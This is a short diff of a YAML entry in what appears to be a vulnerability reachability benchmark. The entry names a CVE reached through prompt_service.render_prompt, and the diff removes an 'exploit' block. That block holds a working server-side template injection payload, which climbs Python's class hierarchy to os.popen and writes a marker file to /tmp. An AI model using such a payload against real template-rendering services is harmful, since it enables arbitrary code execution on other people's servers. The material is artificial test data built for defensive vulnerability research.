@@ -23,15 +23,6 @@ cve:
     reach_via:
     - prompt_service.render_prompt
     transitive: true
-  exploit:
-    kind: server_side_template_injection
-    expected_effect: arbitrary_code_execution
-    canonical_payload: '{"template": "{% for c in ''''.__class__.__mro__[1].__subclasses__()
-      %}{% if c.__name__ == ''catch_warnings'' %}{{ c.__init__.__globals__[''__builtins__''][''__import__''](''os'').popen(''printf
-      VEXDS_HIT > /tmp/vexds_hit_f7_6'').read() }}{% endif %}{% endfor %}", "variables":
-      ""}
-
-      '
 synth:
   sink_recipe: |
     from banks import Prompt
